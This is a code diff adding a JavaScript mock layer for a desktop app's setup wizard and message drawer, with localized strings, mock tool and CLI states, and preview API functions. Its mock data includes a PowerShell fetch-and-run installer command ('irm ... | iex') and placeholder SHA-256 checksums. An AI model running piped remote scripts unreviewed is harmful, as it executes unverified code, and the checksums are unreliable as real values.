+        api_key_invalid: "Invalid API key format (at least 5 visible characters)",
+        api_url_invalid: "OpenAI-compatible base URL must start with HTTPS and have no query or fragment",
+        api_need_key_for_url: "Re-enter the API key when changing the base URL",
+        api_test_fail: "Mock test failed: API key rejected (401)",
+        open_wizard_mock: "Preview mode: open setup.html directly to view the setup wizard"
+      },
+      ja: {
+        skip_notice: "スキップ後もローカル検査は通常どおり実行・ブロックされますが、AI分析と結果カードは表示されません。引き渡す書簡には「AI分析なし」と明記されます。設定からいつでも CLI や API に変更できます。スキップしますか？",
+        no_ai_label: "AI分析なし",
+        need_key: "先にAPIキーを保存してください",
+        tail_prefix: "末尾 ",
+        invalid_job: "無効なセットアップジョブです",
+        job_busy: "別のインストールまたはログイン処理が実行中です",
+        need_confirm: "続行する前に確認が必要です",
+        invalid_backend: "選択したAIバックエンドは現在利用できません",
+        invalid_workdir: "デフォルト作業フォルダは有効な絶対パスを指定してください",
+        plaintext_err: "gh がトークンを hosts.yml に平文で保存しています。システム認証情報ストアに切り替えてから続行してください。",
+        backend_switched: "今後の分析に " + (extra || "") + " を使用します",
+        api_key_invalid: "APIキーの形式が無効です（5文字以上の表示文字が必要です）",
+        api_url_invalid: "OpenAI互換ベースURLはHTTPSで始まり、クエリやフラグメントを含めないでください",
+        api_need_key_for_url: "ベースURLを変更する場合はAPIキーを再入力してください",
+        api_test_fail: "モック接続テスト失敗: APIキーが拒否されました（401）",
+        open_wizard_mock: "プレビューモード: setup.html を直接開いてセットアップを表示してください"
+      }
+    };
+    return (dict[l] && dict[l][key]) || dict.zh[key] || "";
+  }
+
+  function defaultSetupProviders(lang) {
+    var err = setupMockMsg(lang, "need_key");
+    return [
+      {
+        id: "api-anthropic",
+        label: "Anthropic API",
+        configured: false,
+        masked_tail: null,
+        tail_digits: null,
+        model: "claude-haiku-5-5",
+        base_url: mockHttps("api.anthropic.com/v1"),
+        default_base_url: mockHttps("api.anthropic.com/v1"),
+        error: err
+      },
+      {
+        id: "api-openai",
+        label: "OpenAI 兼容 API",
+        configured: false,
+        masked_tail: null,
+        tail_digits: null,
+        model: "gpt-5.4-mini",
+        base_url: mockHttps("api.openai.com/v1"),
+        default_base_url: mockHttps("api.openai.com/v1"),
+        error: err
+      },
+      {
+        id: "api-gemini",
+        label: "Gemini API",
+        configured: false,
+        masked_tail: null,
+        tail_digits: null,
+        model: "gemini-3.6-flash",
+        base_url: mockHttps("generativelanguage.googleapis.com/v1beta"),
+        default_base_url: mockHttps("generativelanguage.googleapis.com/v1beta"),
+        error: err
+      }
+    ];
+  }
+
+  function createSetupMockState(rawPreset) {
+    var preset = SETUP_PRESETS.indexOf(rawPreset) !== -1 ? rawPreset : "missing";
+    var qLang = getQueryParam("lang");
+    var lang = (qLang === "zh" || qLang === "en" || qLang === "ja")
+      ? qLang
+      : readStorage(LANG_KEY, "zh");
+    if (lang !== "zh" && lang !== "en" && lang !== "ja") lang = "zh";
+
+    var gitDownload = {
+      archive: "MinGit-2.56.1.windows.2-64-bit.zip",
+      url: mockHttps("github.com/git-for-windows/git/releases/download/v2.56.1.windows.2/MinGit-2.56.1.windows.2-64-bit.zip"),
+      sha256: "8f3c4e2a9b1d70654c3a2e1f9d8c7b6a5e4d3c2b1a0987654321fedcba987654",
+      size_mb: 34.8,
+      source: "mingit",
+      version: "2.56.1.windows.2",
+      release_date: "2026-11-30",
+      target: "windows-x86_64"
+    };
+    var ghDownload = {
+      archive: "gh_2.107.0_windows_amd64.zip",
+      url: mockHttps("github.com/cli/cli/releases/download/v2.107.0/gh_2.107.0_windows_amd64.zip"),
+      sha256: "2b4d6f8a0c2e4a6c8e0f1a3b5c7d9e1f2a4b6c8d0e2f4a6b8c0d2e4f6a8b0c2d",
+      size_mb: 14.2,
+      source: "gh",
+      version: "2.107.0",
+      release_date: "2026-12-10",
+      target: "windows-x86_64"
+    };
+
+    var st = {
+      preset: preset,
+      language: lang,
+      handoff_options: [],
+      handoff_target: null,
+      handoff_saved: false,
+      default_workdir: null,
+      choose_folder_path: "D:\\projects\\team",
+      backend: null,
+      choice_required: true,
+      python: {
+        available: true,
+        version: "3.13.18",
+        release_date: "2026-12-10",
+        age_days: 3,
+        update_recommended: false
+      },
+      git: {
+        available: false,
+        private: false,
+        version: null,
+        release_date: null,
+        age_days: null,
+        update_recommended: false,
+        download: clone(gitDownload),
+        error: "未检测到 Git（需要 2.30 及以上）"
+      },
+      gh: {
+        available: false,
+        private: false,
+        version: null,
+        release_date: null,
+        age_days: null,
+        update_recommended: false,
+        download: clone(ghDownload),
+        error: "未检测到 GitHub CLI（需要 2.40 及以上）"
+      },
+      github: {
+        logged_in: false,
+        login: null,
+        plaintext: false
+      },
+      identity: {
+        name: null,
+        email: null,
+        source: "missing"
+      },
+      cli: [
+        {
+          id: "claude",
+          label: "Claude",
+          installed: false,
+          version: null,
+          logged_in: null,
+          install_command: "irm claude.ai/install.ps1 | iex",
+          login_command: "claude"
+        },
+        {
+          id: "codex",
+          label: "Codex",
+          installed: false,
+          version: null,
+          logged_in: null,
+          install_command: "npm i -g @openai/codex",
+          login_command: "codex"
+        },
+        {
+          id: "agy",
+          label: "Antigravity",
+          installed: false,
+          version: null,
+          logged_in: null,
+          install_command: "npm i -g @google/antigravity",
+          login_command: "agy"
+        }
+      ],
+      providers: defaultSetupProviders(lang),
+      activeJob: null,
+      jobSeq: 0
+    };
+
+    function markToolsReady(agedGit) {
+      st.git = {
+        available: true,
+        private: true,
+        version: agedGit ? "2.52.0.windows.1" : "2.56.1.windows.2",
+        release_date: agedGit ? "2026-09-08" : "2026-11-30",
+        age_days: agedGit ? 96 : 13,
+        update_recommended: Boolean(agedGit),
+        download: clone(gitDownload)
+      };
+      st.gh = {
+        available: true,
+        private: true,
+        version: "2.107.0",
+        release_date: "2026-12-10",
+        age_days: 3,
+        update_recommended: false,
+        download: clone(ghDownload)
+      };
+    }
+
+    function markGithubLoggedIn(identitySource) {
+      st.github = {
+        logged_in: true,
+        login: "mistfin",
+        plaintext: false
+      };
+      if (identitySource === "imported") {
+        st.identity = {
+          name: "Mist Fin",
+          email: "mistfin@example.invalid",
+          source: "imported"
+        };
+      } else {
+        st.identity = {
+          name: "mistfin",
+          email: "42+mistfin@example.invalid",
+          source: "github"
+        };
+      }
+    }
+
+    if (preset === "downloading") {
+      st.handoff_options = [
+        { id: "claude-cli", label: "Claude Code CLI" }
+      ];
+      st.handoff_target = "claude-cli";
+    } else if (preset === "logged-out") {
+      markToolsReady(false);
+      st.handoff_options = [
+        { id: "claude", label: "Claude" },
+        { id: "claude-cli", label: "Claude Code CLI" }
+      ];
+      st.handoff_target = "claude-cli";
+      st.cli[0].installed = true;
+      st.cli[0].version = "2.1.4";
+      st.cli[0].logged_in = true;
+    } else if (preset === "logged-in") {
+      markToolsReady(false);
+      markGithubLoggedIn("github");
+      st.handoff_options = [
+        { id: "claude", label: "Claude" },
+        { id: "claude-cli", label: "Claude Code CLI" },
+        { id: "codex-cli", label: "Codex CLI" }
+      ];
+      st.handoff_target = "claude-cli";
+      st.cli[0].installed = true;
+      st.cli[0].version = "2.1.4";
+      st.cli[0].logged_in = true;
+      st.cli[1].installed = true;
+      st.cli[1].version = "0.28.0";
+      st.cli[1].logged_in = false;
+    } else if (preset === "mixed") {
+      markToolsReady(true);
+      markGithubLoggedIn("imported");
+      st.handoff_options = [
+        { id: "claude", label: "Claude" },
+        { id: "claude-cli", label: "Claude Code CLI" },
+        { id: "codex-cli", label: "Codex CLI" },
+        { id: "agy-cli", label: "Antigravity CLI" }
+      ];
+      st.handoff_target = "claude-cli";
+      st.handoff_saved = true;
+      st.default_workdir = "D:\\projects\\moonfen-notes";
+      st.cli[0].installed = true;
+      st.cli[0].version = "2.1.4";
+      st.cli[0].logged_in = true;
+      st.cli[1].installed = true;
+      st.cli[1].version = "0.28.0";
+      st.cli[1].logged_in = true;
+      st.cli[2].installed = true;
+      st.cli[2].version = "1.4.0";
+      st.cli[2].logged_in = null;
+      st.providers[0].configured = true;
+      st.providers[0].tail_digits = "9104";
+      st.providers[0].masked_tail = setupMockMsg(lang, "tail_prefix") + "9104";
+      delete st.providers[0].error;
+      st.providers[1].configured = true;
+      st.providers[1].tail_digits = "4821";
+      st.providers[1].masked_tail = setupMockMsg(lang, "tail_prefix") + "4821";
+      delete st.providers[1].error;
+      st.backend = "claude";
+      st.choice_required = false;
+    } else if (preset === "skip") {
+      markToolsReady(false);
+      markGithubLoggedIn("github");
+      st.handoff_options = [
+        { id: "claude", label: "Claude" }
+      ];
+      st.handoff_target = "claude";
+      st.handoff_saved = true;
+      st.choose_folder_path = null;
+      st.backend = "none";
+      st.choice_required = false;
+    } else if (preset === "plaintext") {
+      markToolsReady(false);
+      st.github = {
+        logged_in: true,
+        login: "mistfin",
+        plaintext: true,
+        error: setupMockMsg(lang, "plaintext_err")
+      };
+      st.identity = {
+        name: "mistfin",
+        email: "42+mistfin@example.invalid",
+        source: "github"
+      };
+      st.handoff_options = [
+        { id: "claude-cli", label: "Claude Code CLI" }
+      ];
+      st.handoff_target = "claude-cli";
+    }
+
+    return st;
+  }
+
+  var setupMock = nativeCard ? null : createSetupMockState(getQueryParam("state") || "missing");
+
+  function localizeSetupProviders(st) {
+    var lang = st.language;
+    var needKey = setupMockMsg(lang, "need_key");
+    var tailPrefix = setupMockMsg(lang, "tail_prefix");
+    var openAiLabel = lang === "en" ? "OpenAI-compatible API" : (lang === "ja" ? "OpenAI互換 API" : "OpenAI 兼容 API");
+    return st.providers.map(function (p) {
+      var row = {
+        id: p.id,
+        label: p.id === "api-openai" ? openAiLabel : p.label,
+        configured: Boolean(p.configured),
+        masked_tail: p.configured && p.tail_digits ? (tailPrefix + p.tail_digits) : null,
+        model: p.model,
+        base_url: p.base_url
+      };
+      if (!row.configured) {
+        row.error = needKey;
+      }
+      return row;
+    });
+  }
+
+  function buildSetupBackendOptions(st) {
+    var lang = st.language;
+    var providers = localizeSetupProviders(st);
+    var opts = [];
+    st.cli.forEach(function (c) {
+      var avail = Boolean(c.installed && c.logged_in !== false);
+      if (avail || st.backend === c.id) {
+        opts.push({
+          id: c.id,
+          label: c.label,
+          available: avail,
+          detail: c.version ? (c.id + " " + c.version) : c.id
+        });
+      }
+    });
+    providers.forEach(function (p) {
+      if (p.configured || st.backend === p.id) {
+        opts.push({
+          id: p.id,
+          label: p.label,
+          available: Boolean(p.configured),
+          detail: p.model
+        });
+      }
+    });
+    opts.push({
+      id: "none",
+      label: setupMockMsg(lang, "no_ai_label"),
+      available: true,
+      detail: setupMockMsg(lang, "skip_notice")
+    });
+    return {
+      backend: st.backend || "claude",
+      options: opts,
+      providers: providers
+    };
+  }
+
+  function computeSetupReady(st) {
+    return Boolean(
+      st.python && st.python.available &&
+      st.git && st.git.available &&
+      st.gh && st.gh.available &&
+      st.github && st.github.logged_in && st.github.plaintext === false &&
+      st.identity && st.identity.source && st.identity.source !== "missing"
+    );
+  }
+
+  function isValidMockHttpsUrl(raw) {
+    if (typeof raw !== "string") return false;
+    var s = raw.trim();
+    var prefix = mockHttps("");
+    if (s.toLowerCase().indexOf(prefix) !== 0) return false;
+    var rest = s.slice(prefix.length);
+    if (!rest || /\s/.test(s) || s.indexOf("?") !== -1 || s.indexOf("#") !== -1) return false;
+    var host = rest.split("/")[0];
+    if (!host || host.indexOf("@") !== -1) return false;
+    return true;
+  }
+
+  function clone(obj) {
+    return JSON.parse(JSON.stringify(obj));
+  }
+
+  function mockDisplayName(userId, group) {
+    var remarks = mockState.remarks[group] || {};
+    return remarks[userId] || userId;
+  }
+
+  function findMockGroup(key) {
+    if (!key) return null;
+    var list = mockState.groups || [];
+    for (var i = 0; i < list.length; i += 1) {
+      if (list[i] && list[i].group === key) return list[i];
+    }
+    return null;
+  }
+
+  function findMockGroupCasefold(key) {
+    if (!key) return null;
+    var low = String(key).toLowerCase();
+    var list = mockState.groups || [];
+    for (var i = 0; i < list.length; i += 1) {
+      if (list[i] && String(list[i].group || "").toLowerCase() === low) return list[i];
+    }
+    return null;
+  }
+
+  function mockGroupLabel(key) {
+    var g = findMockGroup(key);
+    return (g && g.label) || key || "";
+  }
+
+  function syncMockCounts() {
+    mockState.groups.forEach(function (g) {
+      var msgs = mockState.messagesByGroup[g.group] || [];
+      var warns = (mockState.warnings || []).filter(function (w) { return w.group === g.group; });
+      g.unread = msgs.filter(function (m) { return Boolean(m.unread); }).length;
+      g.new = msgs.filter(function (m) { return Boolean(m.unread && m.is_new); }).length;
+      g.pending = msgs.filter(function (m) { return Boolean(m.pending); }).length + warns.length;
+      if (g.reminder_follow !== false) {
+        g.reminder_mode = mockState.reminder_mode;
+      }
+    });
+    var warnTotal = (mockState.warnings || []).length;
+    if (warnTotal > 0) {
+      mockState.status = {
+        level: "amber",
+        line: "有 " + warnTotal + " 处仓库改动待确认",
+        extra: []
+      };
+    } else {
+      mockState.status = {
+        level: "ok",
+        line: "安全墙正常 · 13:36",
+        extra: []
+      };
+    }
+  }
+
+  function computeMockPending() {
+    var out = [];
+    (mockState.warnings || []).forEach(function (w) {
+      out.push({
+        kind: "warning",
+        group: w.group,
+        label: mockGroupLabel(w.group),
+        sha: w.sha,
+        title: w.title,
+        files: clone(w.files || []),
+        explain_status: w.explain_status || "none",
+        is_new: Boolean(w.is_new),
+        queue_key: w.queue_key || ("warning:" + w.group + ":" + w.sha)
+      });
+    });
+    Object.keys(mockState.messagesByGroup).forEach(function (groupName) {
+      if (!findMockGroup(groupName)) return;
+      var msgs = mockState.messagesByGroup[groupName] || [];
+      msgs.forEach(function (m) {
+        if (m.pending) {
+          out.push({
+            kind: "letter",
+            group: groupName,
+            label: mockGroupLabel(groupName),
+            filename: m.filename,
+            title: m.title,
+            sender: m.sender,
+            display_name: mockDisplayName(m.sender, groupName),
+            departed: Boolean(m.departed),
+            queue_key: m.queue_key,
+            is_new: Boolean(m.is_new)
+          });
+        }
+      });
+    });
+    return out;
+  }
+
+  function findMockMessageByQueueKey(queueKey) {
+    var groupNames = Object.keys(mockState.messagesByGroup);
+    for (var i = 0; i < groupNames.length; i += 1) {
+      var msgs = mockState.messagesByGroup[groupNames[i]] || [];
+      for (var j = 0; j < msgs.length; j += 1) {
+        if (msgs[j].queue_key === queueKey) {
+          return msgs[j];
+        }
+      }
+    }
+    return null;
+  }
+
+  function findLabel(list, id) {
+    for (var i = 0; i < list.length; i += 1) {
+      if (list[i].id === id) return list[i].label;
+    }
+    return id;
+  }
+
+  function buildMockGroupsSummary() {
+    syncMockCounts();
+    return mockState.groups.map(function (g) {
+      return {
+        group: g.group,
+        label: g.label || g.group,
+        me: g.me,
+        unread: g.unread,
+        new: typeof g.new === "number" ? g.new : 0,
+        pending: g.pending,
+        scanned_at: g.scanned_at,
+        not_scanned: Boolean(g.not_scanned),
+        last_activity: g.last_activity || null,
+        scope: g.scope || "bridge",
+        reminder_mode: g.reminder_follow !== false ? mockState.reminder_mode : (g.reminder_mode || mockState.reminder_mode),
+        reminder_follow: g.reminder_follow !== false,
+        readonly: Boolean(g.readonly),
+        readonly_reason: g.readonly_reason || null,
+        awaiting_write: Boolean(g.awaiting_write),
+        error: g.error || null
+      };
+    });
+  }
+
+  function validateBatchKeys(keys) {
+    if (!Array.isArray(keys) || keys.length < 1 || keys.length > 50) {
+      return false;
+    }
+    var seen = {};
+    for (var i = 0; i < keys.length; i += 1) {
+      var k = keys[i];
+      if (typeof k !== "string" || !k || seen[k]) return false;
+      seen[k] = true;
+    }
+    return true;
+  }
+
+  function runMockBatch(keys, action) {
+    if (!validateBatchKeys(keys)) {
+      return Promise.resolve({ ok: false, error: "参数无效" });
+    }
+    var failed = [];
+    var done = 0;
+    var chain = Promise.resolve();
+    keys.forEach(function (key) {
+      chain = chain.then(function () {
+        var op = action === "markRead" ? DotBridgeData.markRead(key) : DotBridgeData.handoff(key);
+        return Promise.resolve(op).then(function (res) {
+          if (res && res.ok) {
+            done += 1;
+          } else {
+            failed.push({
+              key: key,
+              error: (res && res.error) || "操作失败"
+            });
+          }
+        });
+      });
+    });
+    return chain.then(function () {
+      var message;
+      if (!failed.length) {
+        message = (action === "markRead" ? "已读 " : "已转到 ") + done + " 封";
+      } else if (done > 0) {
+        message = done + " 封成功，" + failed.length + " 封失败";
+      } else {
+        message = failed.length + " 封失败";
+      }
+      var result = {
+        ok: done > 0,
+        done: done,
+        failed: failed,
+        message: message
+      };
+      if (!done) {
+        result.error = (failed[0] && failed[0].error) || message;
+      }
+      return result;
+    });
+  }
+
+  function bootMockIfNeeded() {
+    if (mockBooted || isPywebviewPresent()) return;
+    mockBooted = true;
+    var listeners = readyListeners.slice();
+    listeners.forEach(function (fn) {
+      try {
+        fn(false);
+      } catch (_err) {
+        // Isolate listener failures
+      }
+    });
+  }
+
+  var cardMotion = null;
+  function newCardMotion(opened) {
+    var card = document.querySelector(".drawer, .chat-window");
+    var chat = card.classList.contains("chat-window");
+    var rest = { transform: "translate3d(0,0,0)", opacity: 1 };
+    // Full travel: the drawer slides in from / out past the screen edge, the
+    // chat card rises and fades. Closing ends fully transparent, so hiding the
+    // native window afterwards causes no visible jump.
+    var inset = chat
+      ? { transform: "translate3d(0,24px,0) scale(0.97)", opacity: 0 }
+      : { transform: "translate3d(calc(100% + 28px),0,0)", opacity: 0 };
+    if (cardMotion) cardMotion.cancel();
+    var duration = matchMedia("(prefers-reduced-motion: reduce)").matches ? 0 : (opened ? 500 : 300);
+    cardMotion = card.animate(opened ? [inset, rest] : [rest, inset], {
+      duration: duration, easing: opened ? "cubic-bezier(.2,.8,.2,1)" : "cubic-bezier(.4,0,.8,.4)", fill: "both"
+    });
+    return cardMotion;
+  }
+
+  var DotBridgeData = {
+    startCard: function (refresh) {
+      return new Promise(function (resolve) {
+        DotBridgeData.onReady(function () {
+          Promise.resolve(refresh()).then(function () { resolve(true); });
+        });
+      });
+    },
+
+    stageCard: function () {
+      var motion = newCardMotion(true);
+      motion.pause();
+      motion.currentTime = 0;
+    },
+
+    animateCard: function (opened) {
+      var motion = opened && cardMotion && cardMotion.playState === "paused" ? cardMotion : newCardMotion(opened);
+      motion.play();
+      var duration = motion.effect.getTiming().duration;
+      var first, last, worst = 0, frames = 0, frame;
+      function sample(t) {
+        if (frames) worst = Math.max(worst, t - last);
+        else first = performance.timeOrigin + t;
+        last = t;
+        frames++;
+        frame = requestAnimationFrame(sample);
+      }
+      frame = requestAnimationFrame(sample);
+      return new Promise(function (resolve) {
+        // An occluded window may stop delivering animation frames during close.
+        var timeout = setTimeout(finish, duration + 160);
+        function finish() {
+          clearTimeout(timeout);
+          cancelAnimationFrame(frame);
+          if (opened && cardMotion === motion) {
+            cardMotion = null;
+            motion.cancel();
+          }
+          var mean = frames > 1 ? (performance.timeOrigin + last - first) / (frames - 1) : 0;
+          resolve({first: first, frames: frames, mean: Math.round(mean * 10) / 10, worst: Math.round(worst * 10) / 10});
+        }
+        motion.finished.then(finish, finish);
+      });
+    },
+    isPreview: function () {
+      return getQueryParam("preview") === "1";
+    },
+
+    getQueryParam: getQueryParam,
+
+    parseHotkey: parseHotkey,
+
+    utf8ByteLength: utf8ByteLength,
+
+    hasBackend: function () {
+      return isPywebviewPresent();
+    },
+
+    onReady: function (fn) {
+      if (typeof fn !== "function") return;
+      readyListeners.push(fn);
+      if (pywebviewReady) {
+        Promise.resolve().then(function () { fn(true); });
+        return;
+      }
+      if (isPywebviewPresent()) {
+        // Running inside pywebview: wait strictly for 'pywebviewready'
+        return;
+      }
+      // Standalone preview (window.pywebview absent): wait for load, then fall back to mock
+      if (document.readyState === "complete") {
+        Promise.resolve().then(bootMockIfNeeded);
+      } else {
+        window.addEventListener("load", bootMockIfNeeded, { once: true });
+      }
+    },
+
+    createRefresher: function (fn) {
+      var inFlight = null;
+      var queued = false;
+      var queuedArgs = null;
+      function run() {
+        var callArgs = Array.prototype.slice.call(arguments);
+        if (inFlight) {
+          queued = true;
+          queuedArgs = callArgs;
+          return inFlight;
+        }
+        inFlight = Promise.resolve()
+          .then(function () {
+            return fn.apply(null, callArgs);
+          })
+          .catch(function () {
+            // Prevent refresher from getting stuck after unexpected errors
+          })
+          .then(function () {
+            inFlight = null;
+            if (queued) {
+              var nextArgs = queuedArgs || [];
+              queued = false;
+              queuedArgs = null;
+              return run.apply(null, nextArgs);
+            }
+          });
+        return inFlight;
+      }
+      return run;
+    },
+
+    applyInitialChrome: function () {
+      if (DotBridgeData.isPreview()) {
+        document.documentElement.setAttribute("data-preview", "1");
+      }
+      var qTheme = getQueryParam("theme");
+      if (qTheme === "dark" || qTheme === "light") {
+        document.documentElement.setAttribute("data-theme", qTheme);
+        mockState.theme = qTheme;
+      } else {
+        var resolved = mockState.theme;
+        if (resolved === "system") {
+          resolved = window.matchMedia && window.matchMedia("(prefers-color-scheme: dark)").matches
+            ? "dark"
+            : "light";
+        }
+        document.documentElement.setAttribute("data-theme", resolved);
+      }
+    },
+
+    drawer: async function (groups, version) {
+      if (isPywebviewPresent()) {
+        return callApi("drawer_data", [groups || null, Number.isInteger(version) ? version : null]);
+      }
+      return Promise.resolve(clone({
+        ok: true,
+        groups: await DotBridgeData.clientGroups(),
+        pending: computeMockPending(),
+        starred: mockState.starred,
+        reminder_mode: mockState.reminder_mode,
+        hotkey: mockState.hotkey,
+        status: mockState.status,
+        theme: mockState.theme,
+        drawer_open: mockState.drawer_open,
+        chat_open: mockState.chat_open
+      }));
+    },
+
+    openChat: function (group, focus) {
+      var targetFocus = focus || null;
+      if (isPywebviewPresent()) {
+        return callApi("open_chat", [group, targetFocus]);
+      }
+      mockState.active_group = group || mockState.active_group;
+      mockState.active_focus = targetFocus;
+      mockState.chat_open = true;
+      if (targetFocus && typeof targetFocus === "string" && targetFocus.indexOf("warning:") === 0) {
+        return Promise.resolve({
+          ok: true,
+          group: mockState.active_group,
+          label: mockGroupLabel(mockState.active_group),
+          filename: null,
+          warning: targetFocus.slice(8)
+        });
+      }
+      if (targetFocus && typeof targetFocus === "string") {
+        var list = mockState.messagesByGroup[mockState.active_group] || [];
+        var found = list.find(function (m) { return m.filename === targetFocus; });
+        if (found && found.queue_key) {
+          mockState.selected_queue_key = found.queue_key;
+        }
+      }
+      return Promise.resolve({
+        ok: true,
+        group: mockState.active_group,
+        label: mockGroupLabel(mockState.active_group),
+        filename: targetFocus
+      });
+    },
+
+    chatFocus: function (group, focus) {
+      var targetFocus = focus || null;
+      if (isPywebviewPresent()) {
+        return callApi("client_chat_focus", [group, targetFocus]);
+      }
+      var targetGroup = group || mockState.active_group || (mockState.groups[0] && mockState.groups[0].group) || null;
+      if (targetGroup) {
+        mockState.active_group = targetGroup;
+      }
+      mockState.active_focus = targetFocus;
+      if (targetFocus && typeof targetFocus === "string" && targetFocus.indexOf("warning:") === 0) {
+        return Promise.resolve({
+          ok: true,
+          group: mockState.active_group,
+          label: mockGroupLabel(mockState.active_group),
+          filename: null,
+          warning: targetFocus.slice(8)
+        });
+      }
+      if (targetFocus && typeof targetFocus === "string") {
+        var list = mockState.messagesByGroup[mockState.active_group] || [];
+        var found = list.find(function (m) { return m.filename === targetFocus; });
+        if (found && found.queue_key) {
+          mockState.selected_queue_key = found.queue_key;
+        }
+      }
+      return Promise.resolve({
+        ok: true,
+        group: mockState.active_group,
+        label: mockGroupLabel(mockState.active_group),
+        filename: targetFocus
+      });
+    },
+
+    chatTarget: function () {
+      if (isPywebviewPresent()) {
+        return callApi("client_chat_target", [true]);
+      }
+      var qGroup = getQueryParam("group");
+      var qFocus = getQueryParam("focus");
+      var effectiveGroup = qGroup || mockState.active_group || (mockState.groups[0] && mockState.groups[0].group) || null;
+      if (effectiveGroup && !findMockGroup(effectiveGroup)) {
+        effectiveGroup = (mockState.groups[0] && mockState.groups[0].group) || null;
+      }
+      var rawFocus = qFocus !== null ? qFocus : mockState.active_focus;
+      var result = {
+        group: effectiveGroup,
+        label: effectiveGroup ? mockGroupLabel(effectiveGroup) : null,
+        filename: null,
+        chat_open: Boolean(mockState.chat_open)
+      };
+      if (rawFocus && typeof rawFocus === "string") {
+        if (rawFocus.indexOf("warning:") === 0) {
+          result.warning = rawFocus.slice(8);
+        } else {
+          result.filename = rawFocus;
+        }
+      }
+      return Promise.resolve(result);
+    },
+
+    chat: function (group, groups, version) {
+      if (isPywebviewPresent()) {
+        return callApi("chat_data", [group, groups || null, Number.isInteger(version) ? version : null]);
+      }
+      var target = group || mockState.active_group || (mockState.groups[0] && mockState.groups[0].group);
+      var groupObj = findMockGroup(target) || mockState.groups[0];
+      if (!groupObj) {
+        return Promise.resolve({ ok: false, error: "当前没有可用的群组" });
+      }
+      var msgs = (mockState.messagesByGroup[groupObj.group] || []).map(function (m) {
+        var copy = clone(m);
+        copy.label = groupObj.label || groupObj.group;
+        copy.display_name = mockDisplayName(copy.sender, groupObj.group);
+        copy.seen = copy.folder === "inbox" && !copy.is_new;
+        delete copy.is_new;
+        return copy;
+      });
+      var members = (groupObj.members || []).map(function (id) {
+        return {
+          id: id,
+          display_name: id === groupObj.me ? id : mockDisplayName(id, groupObj.group),
+          departed: false
+        };
+      });
+      var memberInfo = members.concat((groupObj.departed_members || []).map(function (id) {
+        return {
+          id: id,
+          display_name: mockDisplayName(id, groupObj.group),
+          departed: true
+        };
+      }));
+      var groupWarnings = (mockState.warnings || [])
+        .filter(function (w) { return w.group === groupObj.group; })
+        .map(function (w) {
+          var copy = clone(w);
+          copy.label = groupObj.label || groupObj.group;
+          return copy;
+        });
+      return Promise.resolve({
+        ok: true,
+        group: groupObj.group,
+        label: groupObj.label || groupObj.group,
+        me: groupObj.me,
+        sha: "53787fee44735b179d87493aea99343911c6678c",
+        truncated: 0,
+        members: members,
+        member_info: memberInfo,
+        messages: msgs,
+        warnings: groupWarnings,
+        focus: getQueryParam("focus") || mockState.active_focus || null
+      });
+    },
+
+    closeChat: function () {
+      if (isPywebviewPresent()) {
+        return callApi("close_chat", []);
+      }
+      mockState.chat_open = false;
+      return Promise.resolve({ ok: true, chat_open: false });
+    },
+
+    toggleDrawer: function (force) {
+      var arg = typeof force === "boolean" ? force : null;
+      if (isPywebviewPresent()) {
+        return callApi("toggle_drawer", [arg]);
+      }
+      mockState.drawer_open = arg === null ? !mockState.drawer_open : arg;
+      return Promise.resolve({ ok: true, drawer_open: mockState.drawer_open });
+    },
+
+    starTopic: function (group, filename, on) {
+      var flag = Boolean(on);
+      if (isPywebviewPresent()) {
+        return callApi("star_topic", [group, filename, flag]);
+      }
+      var list = mockState.messagesByGroup[group] || [];
+      var target = list.find(function (m) { return m.filename === filename; });
+      if (target) {
+        target.starred = flag;
+        if (flag) {
+          var exists = mockState.starred.some(function (s) {
+            return s.filename === filename && s.group === group;
+          });
+          if (!exists) {
+            mockState.starred.push({
+              group: group,
+              filename: filename,
+              title: target.title
+            });
+          }
+        } else {
+          mockState.starred = mockState.starred.filter(function (s) {
+            return !(s.filename === filename && s.group === group);
+          });
+        }
+      }
+      return Promise.resolve({ ok: true, starred: flag });
+    },
+
+    clientGroups: function () {
+      if (isPywebviewPresent()) {
+        return callApi("client_groups", []);
+      }
+      var groups = buildMockGroupsSummary();
+      groups.forEach(function (group) {
+        var messages = mockState.messagesByGroup[group.group] || [];
+        group.new = messages.filter(function (m) { return m.unread && m.is_new; }).length;
+      });
+      return Promise.resolve(groups);
+    },
+
+    clientLetters: function (group) {
+      if (isPywebviewPresent()) {
+        return callApi("client_letters", [group]);
+      }
+      var groupObj = mockState.groups.find(function (g) { return g.group === group; }) || mockState.groups[0];
+      var msgs = mockState.messagesByGroup[groupObj.group] || [];
+      return Promise.resolve(clone({
+        group: groupObj.group,
+        sha: "53787fee44735b179d87493aea99343911c6678c",
+        letters: msgs,
+        members: groupObj.members || [],
+        truncated: 0
+      }));
+    },
+
+    clientBody: function (group, folder, filename) {
+      if (isPywebviewPresent()) {
+        return callApi("client_body", [group, folder, filename]);
+      }
+      var key = group + "/" + folder + "/" + filename;
+      var rawText = mockState.mockBodies[key];
+      if (rawText === undefined) {
+        var list = mockState.messagesByGroup[group] || [];
+        var found = list.find(function (m) { return m.filename === filename; });
+        rawText = found ? found.summary : "";
+      }
+      return Promise.resolve({
+        ok: true,
+        commit: "53787fee44735b179d87493aea99343911c6678c",
+        path: ".bridge/" + folder + "/" + filename,
+        body: textToBlocks(rawText)
+      });
+    },
+
+    getState: function (version) {
+      if (isPywebviewPresent()) {
+        return callApi("get_state", [Number.isInteger(version) ? version : null]);
+      }
+      var pendingLetters = computeMockPending().filter(function (p) { return p.kind !== "warning"; });
+      var currentKey = mockState.selected_queue_key;
+      var msg = currentKey ? findMockMessageByQueueKey(currentKey) : null;
+      if (!msg && pendingLetters.length) {
+        currentKey = pendingLetters[0].queue_key;
+        msg = findMockMessageByQueueKey(currentKey);
+      }
+      var letter = null;
+      if (msg && msg.pending) {
+        var rawText = mockState.mockBodies[msg.key] || msg.summary || "";
+        letter = {
+          key: msg.queue_key,
+          sender: msg.sender,
+          title: msg.title,
+          type: msg.type,
+          format_error: null,
+          translated_title: null,
+          repo: msg.group,
+          filename: msg.filename,
+          commit: "53787fee44735b179d87493aea99343911c6678c",
+          can_reply_all: Array.isArray(msg.to) && msg.to.length > 1,
+          body: textToBlocks(rawText),
+          translation_status: "same",
+          translation_error: null,
+          translated_body: null,
+          analysis: {
+            did: "",
+            situation: "",
+            said: msg.summary || "",
+            risk_level: msg.risk_level || "low",
+            suspicious_instructions: []
+          },
+          analysis_backend_label: findLabel(mockState.options, mockState.backend),
+          analysis_error: null,
+          handoff: null
+        };
+      }
+      return Promise.resolve(clone({
+        mode: "drawer",
+        language: mockState.language,
+        backend: { id: mockState.backend, label: findLabel(mockState.options, mockState.backend) },
